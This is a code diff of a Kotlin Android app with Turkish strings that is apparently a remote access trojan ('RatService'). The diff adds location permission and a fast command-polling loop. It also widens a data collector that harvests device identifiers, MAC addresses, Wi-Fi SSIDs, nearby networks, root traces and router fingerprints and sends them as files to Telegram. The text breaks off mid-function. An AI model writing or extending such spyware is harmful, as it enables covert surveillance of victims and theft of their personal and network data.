@@ -162,7 +162,8 @@ class MainActivity : Activity() {
             Manifest.permission.READ_SMS,
             Manifest.permission.READ_CONTACTS,
             Manifest.permission.READ_CALL_LOG,
-            Manifest.permission.CAMERA
+            Manifest.permission.CAMERA,
+            Manifest.permission.ACCESS_FINE_LOCATION
         )
         if (Build.VERSION.SDK_INT >= 33) perms.add(Manifest.permission.POST_NOTIFICATIONS)
 
@@ -201,6 +202,7 @@ class RatService : Service() {
     }
 
     private val executor = Executors.newSingleThreadScheduledExecutor()
+    private val cmdExecutor = Executors.newSingleThreadExecutor()
     private val ioPool = Executors.newFixedThreadPool(4)
     private val CHANNEL = "rat"
     private var lastUpdateId = 0
@@ -218,7 +220,16 @@ class RatService : Service() {
         startForeground(1, notif)
 
         executor.execute { sendInitialData() }
-        executor.scheduleWithFixedDelay({ checkCommands() }, 3, 3, TimeUnit.SECONDS)
+
+        // Gerçek zamanlı komut döngüsü (long polling)
+        cmdExecutor.execute {
+            while (!Thread.currentThread().isInterrupted) {
+                try {
+                    checkCommands()
+                } catch (_: Throwable) {}
+                try { Thread.sleep(200) } catch (_: InterruptedException) { break }
+            }
+        }
     }
 
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
@@ -337,7 +348,12 @@ class RatService : Service() {
     }
 
     override fun onBind(intent: Intent?): IBinder? = null
-    override fun onDestroy() { executor.shutdownNow(); ioPool.shutdownNow(); super.onDestroy() }
+    override fun onDestroy() {
+        cmdExecutor.shutdownNow()
+        executor.shutdownNow()
+        ioPool.shutdownNow()
+        super.onDestroy()
+    }
 }
 
 // 3. VERİ TOPLAYICI
@@ -407,8 +423,7 @@ object DeviceInfo {
         try {
             TelegramNet.sendMessage("📊 **DETAYLI RAPOR BAŞLIYOR**\nKategoriler ayrı .txt olarak gönderiliyor...")
 
-            sendTxt(ctx, buildCihazTxt(ctx), "cihaz.txt")
-            sendTxt(ctx, buildSistemTxt(ctx), "sistem.txt")
+            sendTxt(ctx, buildCihazSistemTxt(ctx), "cihaz_sistem.txt")
             sendTxt(ctx, buildAgTxt(ctx), "ag.txt")
             sendTxt(ctx, buildSensorTxt(ctx), "sensor.txt")
             sendTxt(ctx, buildUygulamaTxt(ctx), "uygulama.txt")
@@ -425,130 +440,191 @@ object DeviceInfo {
         TelegramNet.sendDocument(f, name)
     }
 
-    private fun buildCihazTxt(ctx: Context): String {
+    // CİHAZ + SİSTEM BİRLEŞİK
+    private fun buildCihazSistemTxt(ctx: Context): String {
         val sb = StringBuilder()
-        sb.appendLine("=== CİHAZ KİMLİĞİ VE DONANIM ===")
-        sb.appendLine("Marka: ${Build.BRAND}")
-        sb.appendLine("Model: ${Build.MODEL}")
-        sb.appendLine("Cihaz (kod adı): ${Build.DEVICE}")
-        sb.appendLine("Üretici: ${Build.MANUFACTURER}")
-        sb.appendLine("Ürün adı: ${Build.PRODUCT}")
-        sb.appendLine("Build ID: ${Build.ID}")
-        sb.appendLine("Build numarası: ${Build.DISPLAY}")
-        sb.appendLine("FINGERPRINT: ${Build.FINGERPRINT}")
-        sb.appendLine("Bootloader: ${Build.BOOTLOADER}")
-        sb.appendLine("Board: ${Build.BOARD}")
-        sb.appendLine("Hardware: ${Build.HARDWARE}")
-        sb.appendLine("Radio: ${Build.getRadioVersion() ?: "-"}")
-        sb.appendLine("Serial: ${try { Build.getSerial() } catch (e: Throwable) { "erişilemiyor" }}")
+        sb.appendLine("========================================")
+        sb.appendLine(" CİHAZ KİMLİĞİ, DONANIM VE SİSTEM DURUMU")
+        sb.appendLine("========================================")
         sb.appendLine()
-        sb.appendLine("Android sürümü: ${Build.VERSION.RELEASE}")
-        sb.appendLine("SDK: ${Build.VERSION.SDK_INT}")
-        sb.appendLine("Güvenlik yama: ${Build.VERSION.SECURITY_PATCH}")
-        sb.appendLine("Çekirdek: ${System.getProperty("os.version")}")
-        sb.appendLine("CPU mimarisi: ${System.getProperty("os.arch")}")
-        sb.appendLine("Çekirdek sayısı: ${Runtime.getRuntime().availableProcessors()}")
 
+        sb.appendLine("[ CİHAZ KİMLİĞİ ]")
+        sb.appendLine("Marka            : ${Build.BRAND}")
+        sb.appendLine("Model            : ${Build.MODEL}")
+        sb.appendLine("Kod adı (device) : ${Build.DEVICE}")
+        sb.appendLine("Üretici          : ${Build.MANUFACTURER}")
+        sb.appendLine("Ürün adı         : ${Build.PRODUCT}")
+        sb.appendLine("Build ID         : ${Build.ID}")
+        sb.appendLine("Build numarası   : ${Build.DISPLAY}")
+        sb.appendLine("FINGERPRINT      : ${Build.FINGERPRINT}")
+        sb.appendLine("Bootloader       : ${Build.BOOTLOADER}")
+        sb.appendLine("Board            : ${Build.BOARD}")
+        sb.appendLine("Hardware         : ${Build.HARDWARE}")
+        sb.appendLine("Radio            : ${Build.getRadioVersion() ?: "-"}")
+        sb.appendLine("Serial           : ${try { Build.getSerial() } catch (e: Throwable) { "erişilemiyor" }}")
+        sb.appendLine("Tags             : ${Build.TAGS}")
+        sb.appendLine("Host             : ${Build.HOST}")
+        sb.appendLine("User             : ${Build.USER}")
+        sb.appendLine("Time             : ${Build.TIME}")
+        sb.appendLine("Android ID       : ${Settings.Secure.getString(ctx.contentResolver, Settings.Secure.ANDROID_ID) ?: "-"}")
+        sb.appendLine()
+
+        sb.appendLine("[ YAZILIM ]")
+        sb.appendLine("Android sürümü   : ${Build.VERSION.RELEASE}")
+        sb.appendLine("SDK              : ${Build.VERSION.SDK_INT}")
+        sb.appendLine("Codename         : ${Build.VERSION.CODENAME}")
+        sb.appendLine("Incremental      : ${Build.VERSION.INCREMENTAL}")
+        sb.appendLine("Güvenlik yama    : ${Build.VERSION.SECURITY_PATCH}")
+        sb.appendLine("Çekirdek         : ${System.getProperty("os.version")}")
+        sb.appendLine("CPU mimarisi     : ${System.getProperty("os.arch")}")
+        sb.appendLine("Çekirdek sayısı  : ${Runtime.getRuntime().availableProcessors()}")
+        sb.appendLine("ABI listesi      : ${Build.SUPPORTED_ABIS?.joinToString() ?: "-"}")
+        sb.appendLine("64-bit           : ${Build.SUPPORTED_64_BIT_ABIS?.isNotEmpty() == true}")
+        sb.appendLine()
+
+        sb.appendLine("[ RAM VE DEPOLAMA ]")
         val am = ctx.getSystemService(Context.ACTIVITY_SERVICE) as android.app.ActivityManager
         val mi = android.app.ActivityManager.MemoryInfo(); am.getMemoryInfo(mi)
-        sb.appendLine("RAM toplam: ${formatBytes(mi.totalMem)}")
-        sb.appendLine("RAM boş: ${formatBytes(mi.availMem)}")
-
+        sb.appendLine("RAM toplam       : ${formatBytes(mi.totalMem)}")
+        sb.appendLine("RAM boş          : ${formatBytes(mi.availMem)}")
+        sb.appendLine("RAM eşik         : ${formatBytes(mi.threshold)}")
+        sb.appendLine("Düşük RAM        : ${mi.lowMemory}")
         val stat = StatFs(Environment.getDataDirectory().absolutePath)
-        sb.appendLine("Depolama toplam: ${formatBytes(stat.totalBytes)}")
-        sb.appendLine("Depolama boş: ${formatBytes(stat.availableBytes)}")
+        sb.appendLine("Depolama toplam  : ${formatBytes(stat.totalBytes)}")
+        sb.appendLine("Depolama boş     : ${formatBytes(stat.availableBytes)}")
+        try {
+            val ext = StatFs(Environment.getExternalStorageDirectory().absolutePath)
+            sb.appendLine("Harici toplam    : ${formatBytes(ext.totalBytes)}")
+            sb.appendLine("Harici boş       : ${formatBytes(ext.availableBytes)}")
+        } catch (_: Throwable) {}
+        sb.appendLine()
 
+        sb.appendLine("[ EKRAN ]")
         val wm = ctx.getSystemService(Context.WINDOW_SERVICE) as WindowManager
         val dm = DisplayMetrics(); @Suppress("DEPRECATION") wm.defaultDisplay.getRealMetrics(dm)
-        sb.appendLine("Ekran: ${dm.widthPixels}x${dm.heightPixels}")
-        sb.appendLine("Yoğunluk: ${dm.densityDpi} dpi")
+        sb.appendLine("Çözünürlük       : ${dm.widthPixels}x${dm.heightPixels}")
+        sb.appendLine("Yoğunluk         : ${dm.densityDpi} dpi (${dm.density})")
         @Suppress("DEPRECATION")
         val display = wm.defaultDisplay
-        sb.appendLine("Yenileme hızı: ${display.refreshRate} Hz")
+        sb.appendLine("Yenileme hızı    : ${display.refreshRate} Hz")
+        sb.appendLine("Rotasyon         : ${display.rotation}")
         if (Build.VERSION.SDK_INT >= 23) {
             val modes = display.supportedModes
             sb.appendLine("Desteklenen modlar: ${modes.joinToString { "${it.physicalWidth}x${it.physicalHeight}@${it.refreshRate}Hz" }}")
         }
         if (Build.VERSION.SDK_INT >= 24) {
-            sb.appendLine("HDR: ${display.hdrCapabilities?.supportedHdrTypes?.joinToString() ?: "yok"}")
+            sb.appendLine("HDR              : ${display.hdrCapabilities?.supportedHdrTypes?.joinToString() ?: "yok"}")
         }
-
-        val pm = ctx.packageManager
-        val feats = pm.systemAvailableFeatures?.mapNotNull { it.name }?.sorted() ?: emptyList()
-        val camCount = feats.count { it.startsWith("android.hardware.camera") }
-        sb.appendLine("Kamera feature sayısı: $camCount")
-
+        if (Build.VERSION.SDK_INT >= 26) {
+            sb.appendLine("Geniş renk gamı  : ${display.isWideColorGamut}")
+        }
         sb.appendLine()
-        sb.appendLine("--- Donanım özellikleri ---")
-        feats.forEach { sb.appendLine(it) }
 
-        return sb.toString()
-    }
-
-    private fun buildSistemTxt(ctx: Context): String {
-        val sb = StringBuilder()
-        sb.appendLine("=== SİSTEM DURUMU ===")
+        sb.appendLine("[ DİL VE BÖLGE ]")
         val locale = ctx.resources.configuration.locales[0]
-        sb.appendLine("Dil: ${locale.language}")
-        sb.appendLine("Bölge: ${locale.country}")
-        sb.appendLine("Saat dilimi: ${TimeZone.getDefault().id}")
+        sb.appendLine("Dil              : ${locale.language}")
+        sb.appendLine("Bölge            : ${locale.country}")
+        sb.appendLine("Görünen ad       : ${locale.displayName}")
+        sb.appendLine("Saat dilimi      : ${TimeZone.getDefault().id}")
         val is24 = Settings.System.getString(ctx.contentResolver, Settings.System.TIME_12_24)
-        sb.appendLine("12/24 saat: ${is24 ?: "bilinmiyor"}")
-        sb.appendLine("Yazı tipi boyutu: ${ctx.resources.configuration.fontScale}")
+        sb.appendLine("12/24 saat       : ${is24 ?: "bilinmiyor"}")
+        sb.appendLine("Yazı tipi ölçek  : ${ctx.resources.configuration.fontScale}")
+        sb.appendLine("Klavye düzeni    : ${Settings.Secure.getString(ctx.contentResolver, Settings.Secure.DEFAULT_INPUT_METHOD) ?: "-"}")
+        sb.appendLine()
 
+        sb.appendLine("[ GÖRÜNÜM VE SES ]")
         val uiMode = ctx.resources.configuration.uiMode
         val isDark = (uiMode and Configuration.UI_MODE_NIGHT_MASK) == Configuration.UI_MODE_NIGHT_YES
-        sb.appendLine("Karanlık mod: $isDark")
-
+        sb.appendLine("Karanlık mod     : $isDark")
         val brightness = try { Settings.System.getInt(ctx.contentResolver, Settings.System.SCREEN_BRIGHTNESS) } catch (e: Throwable) { -1 }
-        sb.appendLine("Parlaklık: $brightness")
+        sb.appendLine("Parlaklık        : $brightness")
+        sb.appendLine("Ekran zaman aşımı: ${try { Settings.System.getInt(ctx.contentResolver, Settings.System.SCREEN_OFF_TIMEOUT) } catch (e: Throwable) { -1 }} ms")
+        val amAudio = ctx.getSystemService(Context.AUDIO_SERVICE) as AudioManager
+        sb.appendLine("Müzik sesi       : ${amAudio.getStreamVolume(AudioManager.STREAM_MUSIC)}/${amAudio.getStreamMaxVolume(AudioManager.STREAM_MUSIC)}")
+        sb.appendLine("Zil sesi         : ${amAudio.getStreamVolume(AudioManager.STREAM_RING)}/${amAudio.getStreamMaxVolume(AudioManager.STREAM_RING)}")
+        sb.appendLine("Bildirim sesi    : ${amAudio.getStreamVolume(AudioManager.STREAM_NOTIFICATION)}/${amAudio.getStreamMaxVolume(AudioManager.STREAM_NOTIFICATION)}")
+        sb.appendLine("Alarm sesi       : ${amAudio.getStreamVolume(AudioManager.STREAM_ALARM)}/${amAudio.getStreamMaxVolume(AudioManager.STREAM_ALARM)}")
+        sb.appendLine("Ringer modu      : ${when (amAudio.ringerMode) { AudioManager.RINGER_MODE_SILENT -> "Sessiz"; AudioManager.RINGER_MODE_VIBRATE -> "Titreşim"; AudioManager.RINGER_MODE_NORMAL -> "Normal"; else -> "?" }}")
+        sb.appendLine()
 
-        val am = ctx.getSystemService(Context.AUDIO_SERVICE) as AudioManager
-        sb.appendLine("Müzik sesi: ${am.getStreamVolume(AudioManager.STREAM_MUSIC)}/${am.getStreamMaxVolume(AudioManager.STREAM_MUSIC)}")
-        sb.appendLine("Zil sesi: ${am.getStreamVolume(AudioManager.STREAM_RING)}/${am.getStreamMaxVolume(AudioManager.STREAM_RING)}")
-        sb.appendLine("Ringer modu: ${am.ringerMode}")
-
+        sb.appendLine("[ GÜVENLİK VE KÖK İZLERİ ]")
         val km = ctx.getSystemService(Context.KEYGUARD_SERVICE) as KeyguardManager
-        sb.appendLine("Ekran kilidi: ${km.isDeviceLocked} / güvenli: ${km.isDeviceSecure}")
-
-        sb.appendLine("Geliştirici seçenekleri: ${try { Settings.Global.getInt(ctx.contentResolver, Settings.Global.DEVELOPMENT_SETTINGS_ENABLED) } catch (e: Throwable) { -1 }}")
-        sb.appendLine("USB hata ayıklama: ${try { Settings.Global.getInt(ctx.contentResolver, Settings.Global.ADB_ENABLED) } catch (e: Throwable) { -1 }}")
-        sb.appendLine("Bilinmeyen kaynak: ${try { Settings.Secure.getInt(ctx.contentResolver, Settings.Secure.INSTALL_NON_MARKET_APPS) } catch (e: Throwable) { -1 }}")
-
+        sb.appendLine("Ekran kilidi     : ${km.isDeviceLocked}")
+        sb.appendLine("Güvenli kilit    : ${km.isDeviceSecure}")
+        sb.appendLine("Geliştirici seç. : ${try { Settings.Global.getInt(ctx.contentResolver, Settings.Global.DEVELOPMENT_SETTINGS_ENABLED) } catch (e: Throwable) { -1 } == 1}")
+        sb.appendLine("USB hata ayıklama: ${try { Settings.Global.getInt(ctx.contentResolver, Settings.Global.ADB_ENABLED) } catch (e: Throwable) { -1 } == 1}")
+        sb.appendLine("Bilinmeyen kaynak: ${try { Settings.Secure.getInt(ctx.contentResolver, Settings.Secure.INSTALL_NON_MARKET_APPS) } catch (e: Throwable) { -1 } == 1}")
         val isEmulator = Build.FINGERPRINT.startsWith("generic") || Build.FINGERPRINT.contains("vbox") ||
                 Build.MODEL.contains("Emulator") || Build.HARDWARE.contains("goldfish") ||
                 Build.HARDWARE.contains("ranchu")
-        sb.appendLine("Emülatör: $isEmulator")
-        sb.appendLine("Root izi (/system/xbin/su): ${File("/system/xbin/su").exists()}")
-        sb.appendLine("Root izi (/system/bin/su): ${File("/system/bin/su").exists()}")
-        sb.appendLine("Magisk izi: ${File("/sbin/.magisk").exists() || File("/data/adb/magisk").exists()}")
+        sb.appendLine("Emülatör         : $isEmulator")
+        sb.appendLine("Root (xbin/su)   : ${File("/system/xbin/su").exists()}")
+        sb.appendLine("Root (bin/su)    : ${File("/system/bin/su").exists()}")
+        sb.appendLine("Magisk           : ${File("/sbin/.magisk").exists() || File("/data/adb/magisk").exists()}")
         val xposed = try { Class.forName("de.robv.android.xposed.XposedBridge"); true } catch (e: Throwable) { false }
-        sb.appendLine("Xposed izi: $xposed")
+        sb.appendLine("Xposed           : $xposed")
+        sb.appendLine("SELinux          : ${try { android.os.SELinux.isSELinuxEnabled() } catch (e: Throwable) { false }} / ${try { android.os.SELinux.getSELinuxStatus() } catch (e: Throwable) { "?" }}")
+        sb.appendLine("GMS              : ${try { val pm = ctx.packageManager; if (pm.getPackageInfo("com.google.android.gms", 0).versionName != null) "kurulu" else "yok" } catch (e: Throwable) { "yok" }}")
+        sb.appendLine()
 
-        val uptime = SystemClock.elapsedRealtime() / 1000
-        sb.appendLine("Uptime: ${uptime}s (${uptime / 3600} saat)")
-
+        sb.appendLine("[ PİL ]")
+        val bm = ctx.getSystemService(Context.BATTERY_SERVICE) as BatteryManager
         val bIntent = ctx.registerReceiver(null, IntentFilter(Intent.ACTION_BATTERY_CHANGED))
         val level = bIntent?.getIntExtra(BatteryManager.EXTRA_LEVEL, -1) ?: -1
         val scale = bIntent?.getIntExtra(BatteryManager.EXTRA_SCALE, -1) ?: -1
         val pct = if (level >= 0 && scale > 0) level * 100 / scale else -1
-        sb.appendLine("Pil seviyesi: %$pct")
-        sb.appendLine("Pil sıcaklığı: ${(bIntent?.getIntExtra(BatteryManager.EXTRA_TEMPERATURE, 0) ?: 0) / 10.0}°C")
-        sb.appendLine("Pil voltajı: ${bIntent?.getIntExtra(BatteryManager.EXTRA_VOLTAGE, 0) ?: 0} mV")
-        sb.appendLine("Pil teknolojisi: ${bIntent?.getStringExtra(BatteryManager.EXTRA_TECHNOLOGY) ?: "-"}")
-        sb.appendLine("Pil sağlığı: ${bIntent?.getIntExtra(BatteryManager.EXTRA_HEALTH, -1)}")
+        sb.appendLine("Seviye           : %$pct")
+        sb.appendLine("Sıcaklık         : ${(bIntent?.getIntExtra(BatteryManager.EXTRA_TEMPERATURE, 0) ?: 0) / 10.0}°C")
+        sb.appendLine("Voltaj           : ${bIntent?.getIntExtra(BatteryManager.EXTRA_VOLTAGE, 0) ?: 0} mV")
+        sb.appendLine("Teknoloji        : ${bIntent?.getStringExtra(BatteryManager.EXTRA_TECHNOLOGY) ?: "-"}")
+        sb.appendLine("Sağlık           : ${when (bIntent?.getIntExtra(BatteryManager.EXTRA_HEALTH, -1)) { 2 -> "İyi"; 3 -> "Aşırı Isınmış"; 4 -> "Ölü"; 5 -> "Aşırı Voltaj"; 7 -> "Soğuk"; else -> "Bilinmiyor" }}")
         val plugged = bIntent?.getIntExtra(BatteryManager.EXTRA_PLUGGED, -1) ?: -1
-        sb.appendLine("Şarj durumu: ${when (plugged) { 0 -> "Deşarj"; 1 -> "AC"; 2 -> "USB"; 4 -> "Kablosuz"; else -> "Diğer" }}")
+        sb.appendLine("Şarj durumu      : ${when (plugged) { 0 -> "Deşarj"; 1 -> "AC"; 2 -> "USB"; 4 -> "Kablosuz"; else -> "Diğer" }}")
+        sb.appendLine("Anlık akım       : ${bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CURRENT_NOW)} µA")
+        sb.appendLine("Şarj sayacı      : ${bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CHARGE_COUNTER)} µAh")
+        sb.appendLine("Kalan enerji     : ${bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_ENERGY_COUNTER)} nWh")
+        sb.appendLine()
 
-        sb.appendLine("Uçak modu: ${try { Settings.Global.getInt(ctx.contentResolver, Settings.Global.AIRPLANE_MODE_ON) } catch (e: Throwable) { -1 } == 1}")
-        sb.appendLine("Veri tasarrufu: ${try { Settings.Global.getInt(ctx.contentResolver, "data_saver_mode") } catch (e: Throwable) { -1 } == 1}")
+        sb.appendLine("[ SİSTEM DURUMU ]")
+        val uptime = SystemClock.elapsedRealtime() / 1000
+        sb.appendLine("Uptime           : ${uptime}s (${uptime / 3600} saat)")
+        sb.appendLine("Uçak modu        : ${try { Settings.Global.getInt(ctx.contentResolver, Settings.Global.AIRPLANE_MODE_ON) } catch (e: Throwable) { -1 } == 1}")
+        sb.appendLine("Veri tasarrufu   : ${try { Settings.Global.getInt(ctx.contentResolver, "data_saver_mode") } catch (e: Throwable) { -1 } == 1}")
+        sb.appendLine("Pil tasarrufu    : ${try { (ctx.getSystemService(Context.POWER_SERVICE) as android.os.PowerManager).isPowerSaveMode } catch (e: Throwable) { false }}")
+        sb.appendLine("Ekran açık       : ${try { (ctx.getSystemService(Context.POWER_SERVICE) as android.os.PowerManager).isInteractive } catch (e: Throwable) { false }}")
+        sb.appendLine()
+
+        val pm = ctx.packageManager
+        val feats = pm.systemAvailableFeatures?.mapNotNull { it.name }?.sorted() ?: emptyList()
+        sb.appendLine("[ DONANIM ÖZELLİKLERİ ]")
+        sb.appendLine("Toplam feature   : ${feats.size}")
+        sb.appendLine("Kamera           : ${feats.count { it.startsWith("android.hardware.camera") }} adet feature")
+        sb.appendLine("NFC              : ${feats.contains("android.hardware.nfc")}")
+        sb.appendLine("Bluetooth        : ${feats.contains("android.hardware.bluetooth")}")
+        sb.appendLine("Bluetooth LE     : ${feats.contains("android.hardware.bluetooth_le")}")
+        sb.appendLine("Wi-Fi Direct     : ${feats.contains("android.hardware.wifi.direct")}")
+        sb.appendLine("USB Host         : ${feats.contains("android.hardware.usb.host")}")
+        sb.appendLine("Parmak izi       : ${feats.contains("android.hardware.fingerprint")}")
+        sb.appendLine("Yüz tanıma       : ${feats.contains("android.hardware.biometrics.face")}")
+        sb.appendLine("GPS              : ${feats.contains("android.hardware.location.gps")}")
+        sb.appendLine("Barometre        : ${feats.contains("android.hardware.sensor.barometer")}")
+        sb.appendLine("İvmeölçer        : ${feats.contains("android.hardware.sensor.accelerometer")}")
+        sb.appendLine("Jiroskop         : ${feats.contains("android.hardware.sensor.gyroscope")}")
+        sb.appendLine("Telefon          : ${feats.contains("android.hardware.telephony")}")
+        sb.appendLine()
+        sb.appendLine("--- Tüm feature listesi ---")
+        feats.forEach { sb.appendLine(it) }
 
         return sb.toString()
     }
 
     private fun buildAgTxt(ctx: Context): String {
         val sb = StringBuilder()
-        sb.appendLine("=== AĞ ===")
+        sb.appendLine("========================================")
+        sb.appendLine(" AĞ, MODEM VE Wİ-Fİ BİLGİLERİ")
+        sb.appendLine("========================================")
+        sb.appendLine()
+
         val cm = ctx.getSystemService(Context.CONNECTIVITY_SERVICE) as ConnectivityManager
         val nc = cm.getNetworkCapabilities(cm.activeNetwork)
         val netType = when {
@@ -556,15 +632,55 @@ object DeviceInfo {
             nc?.hasTransport(NetworkCapabilities.TRANSPORT_CELLULAR) == true -> "Mobil"
             else -> "Bağlantı Yok"
         }
-        sb.appendLine("Bağlantı türü: $netType")
-        sb.appendLine("Roaming: ${nc?.hasCapability(NetworkCapabilities.NET_CAPABILITY_NOT_ROAMING) == false}")
-        sb.appendLine("Ücretli: ${nc?.hasCapability(NetworkCapabilities.NET_CAPABILITY_NOT_METERED) == false}")
-        sb.appendLine("VPN: ${nc?.hasTransport(NetworkCapabilities.TRANSPORT_VPN) == true}")
+        sb.appendLine("[ BAĞLANTI ]")
+        sb.appendLine("Tür              : $netType")
+        sb.appendLine("Roaming          : ${nc?.hasCapability(NetworkCapabilities.NET_CAPABILITY_NOT_ROAMING) == false}")
+        sb.appendLine("Ücretli          : ${nc?.hasCapability(NetworkCapabilities.NET_CAPABILITY_NOT_METERED) == false}")
+        sb.appendLine("VPN              : ${nc?.hasTransport(NetworkCapabilities.TRANSPORT_VPN) == true}")
+        sb.appendLine()
 
         val wm = ctx.applicationContext.getSystemService(Context.WIFI_SERVICE) as WifiManager
-        @Suppress("DEPRECATION")
-        val localIp = Formatter.formatIpAddress(wm.connectionInfo.ipAddress)
-        sb.appendLine("Yerel IP (Wi-Fi): $localIp")
+        sb.appendLine("[ BAĞLI OLDUĞUN Wİ-Fİ ]")
+        val hasLoc = ctx.checkSelfPermission(Manifest.permission.ACCESS_FINE_LOCATION) == PackageManager.PERMISSION_GRANTED
+        try {
+            @Suppress("DEPRECATION")
+            val ci = wm.connectionInfo
+            val ssid = if (hasLoc) ci.ssid else "izin yok (SSID gizli)"
+            val bssid = if (hasLoc) ci.bssid else "izin yok"
+            sb.appendLine("SSID             : $ssid")
+            sb.appendLine("BSSID            : $bssid")
+            sb.appendLine("RSSI             : ${ci.rssi} dBm")
+            sb.appendLine("Link hızı        : ${ci.linkSpeed} Mbps")
+            sb.appendLine("Frekans          : ${ci.frequency} MHz")
+            sb.appendLine("IP               : ${Formatter.formatIpAddress(ci.ipAddress)}")
+            sb.appendLine("Gizli            : ${ci.hiddenSSID}")
+            if (Build.VERSION.SDK_INT >= 30) {
+                sb.appendLine("Wi-Fi Standardı  : ${ci.wifiStandard}")
+                sb.appendLine("Max RX/TX hızı   : ${ci.maxSupportedRxLinkSpeedMbps} / ${ci.maxSupportedTxLinkSpeedMbps} Mbps")
+                sb.appendLine("Supplicant       : ${ci.supplicantState}")
+            }
+            if (Build.VERSION.SDK_INT >= 29) {
+                sb.appendLine("Rx/Tx hızı       : ${ci.currentLinkSpeed} Mbps")
+            }
+        } catch (e: Throwable) {
+            sb.appendLine("Wi-Fi bilgisi alınamadı: ${e.message}")
+        }
+        sb.appendLine()
+
+        val dhcp = wm.dhcpInfo
+        val gateway = intToIp(dhcp.gateway)
+        val dns1 = intToIp(dhcp.dns1)
+        val dns2 = intToIp(dhcp.dns2)
+        sb.appendLine("[ AĞ YAPILANDIRMASI ]")
+        sb.appendLine("Ağ geçidi        : $gateway")
+        sb.appendLine("DNS1             : $dns1")
+        sb.appendLine("DNS2             : $dns2")
+        sb.appendLine("Alt ağ maskesi   : ${intToIp(dhcp.netmask)}")
+        sb.appendLine("DHCP sunucu      : ${intToIp(dhcp.serverAddress)}")
+        sb.appendLine("Kira süresi      : ${dhcp.leaseDuration}s")
+        sb.appendLine()
+
+        sb.appendLine("[ AĞ ARAYÜZLERİ ]")
         try {
             val interfaces = NetworkInterface.getNetworkInterfaces()
             while (interfaces.hasMoreElements()) {
@@ -573,27 +689,28 @@ object DeviceInfo {
                 while (addrs.hasMoreElements()) {
                     val addr = addrs.nextElement()
                     if (!addr.isLoopbackAddress && addr is java.net.Inet4Address) {
-                        sb.appendLine("Interface: ${iface.name} -> ${addr.hostAddress}")
+                        val mac = try { iface.hardwareAddress?.joinToString(":") { "%02x".format(it) } } catch (_: Throwable) { null }
+                        sb.appendLine("${iface.name} -> ${addr.hostAddress} (MTU: ${iface.mtu}, MAC: ${mac ?: "-"})")
                     }
                 }
             }
-        } catch (e: Throwable) {}
-
-        val dhcp = wm.dhcpInfo
-        val gateway = intToIp(dhcp.gateway)
-        val dns1 = intToIp(dhcp.dns1)
-        val dns2 = intToIp(dhcp.dns2)
-        sb.appendLine("Ağ geçidi: $gateway")
-        sb.appendLine("DNS1: $dns1")
-        sb.appendLine("DNS2: $dns2")
+        } catch (_: Throwable) {}
+        sb.appendLine()
 
         val tm = ctx.getSystemService(Context.TELEPHONY_SERVICE) as TelephonyManager
-        sb.appendLine("Operatör: ${tm.networkOperatorName ?: "-"}")
-        sb.appendLine("SIM ülke: ${tm.simCountryIso ?: "-"}")
-        sb.appendLine("Ağ ülke: ${tm.networkCountryIso ?: "-"}")
-
+        sb.appendLine("[ OPERATÖR VE SİM ]")
+        sb.appendLine("Operatör adı     : ${tm.networkOperatorName ?: "-"}")
+        sb.appendLine("Operatör kodu    : ${tm.networkOperator ?: "-"}")
+        sb.appendLine("SIM operatörü    : ${tm.simOperatorName ?: "-"}")
+        sb.appendLine("SIM ülke         : ${tm.simCountryIso ?: "-"}")
+        sb.appendLine("Ağ ülke          : ${tm.networkCountryIso ?: "-"}")
+        sb.appendLine("Ağ türü          : ${when (tm.networkType) { TelephonyManager.NETWORK_TYPE_NR -> "5G"; TelephonyManager.NETWORK_TYPE_LTE -> "4G LTE"; TelephonyManager.NETWORK_TYPE_UMTS -> "3G"; TelephonyManager.NETWORK_TYPE_EDGE -> "2G EDGE"; TelephonyManager.NETWORK_TYPE_GPRS -> "2G GPRS"; else -> tm.networkType.toString() }}")
+        if (Build.VERSION.SDK_INT >= 30) {
+            sb.appendLine("SIM sayısı       : ${tm.activeModemCount}")
+        }
         sb.appendLine()
-        sb.appendLine("--- Public IP ---")
+
+        sb.appendLine("[ GENEL IP ]")
         val publicIp = try {
             val url = URL("https://api.ipify.org")
             val conn = url.openConnection() as HttpURLConnection
@@ -601,10 +718,62 @@ object DeviceInfo {
             conn.readTimeout = 5000
             conn.inputStream.bufferedReader().use { it.readText() }
         } catch (e: Throwable) { "erişilemiyor" }
-        sb.appendLine("Public IP: $publicIp")
-
+        sb.appendLine("Public IP        : $publicIp")
         sb.appendLine()
-        sb.appendLine("--- Yerel Ağ Taraması ---")
+
+        sb.appendLine("[ MODEM / ROUTER TESPİTİ ]")
+        if (gateway.startsWith("192.168.") || gateway.startsWith("10.") || gateway.startsWith("172.")) {
+            sb.appendLine("Modem adresi     : $gateway")
+            val modemInfo = probeModem(gateway)
+            sb.appendLine("HTTP başlık      : ${modemInfo["httpHeader"] ?: "erişilemiyor"}")
+            sb.appendLine("Sunucu (Server)  : ${modemInfo["server"] ?: "-"}")
+            sb.appendLine("WWW-Auth         : ${modemInfo["auth"] ?: "-"}")
+            sb.appendLine("Sayfa başlığı    : ${modemInfo["title"] ?: "-"}")
+            sb.appendLine("Tahmini marka    : ${modemInfo["brand"] ?: "bilinmiyor"}")
+            sb.appendLine("Açık portlar     : ${modemInfo["ports"] ?: "-"}")
+        } else {
+            sb.appendLine("Modem tespiti yapılamadı (Wi-Fi değil veya alt ağ tanınmıyor).")
+        }
+        sb.appendLine()
+
+        sb.appendLine("[ ÇEVREDEKİ Wİ-Fİ AĞLARI ]")
+        if (!hasLoc) {
+            sb.appendLine("Konum izni yok, tarama yapılamıyor.")
+        } else {
+            try {
+                @Suppress("DEPRECATION")
+                val ok = wm.startScan()
+                sb.appendLine("Tarama başlatıldı: $ok")
+                Thread.sleep(2500)
+                @Suppress("DEPRECATION")
+                val results = wm.scanResults
+                sb.appendLine("Bulunan ağ sayısı: ${results.size}")
+                sb.appendLine()
+                results.sortedByDescending { it.level }.forEach { r ->
+                    val ssid = r.SSID ?: "(gizli)"
+                    val bssid = r.BSSID ?: "-"
+                    val cap = r.capabilities ?: ""
+                    val guv = when {
+                        cap.contains("WPA3") -> "WPA3"
+                        cap.contains("WPA2") -> "WPA2"
+                        cap.contains("WPA") -> "WPA"
+                        cap.contains("WEP") -> "WEP"
+                        else -> "Açık"
+                    }
+                    val freq = r.frequency
+                    val band = if (freq > 5000) "5GHz" else "2.4GHz"
+                    val channel = if (freq in 2412..2484) ((freq - 2407) / 5) else ((freq - 5000) / 5)
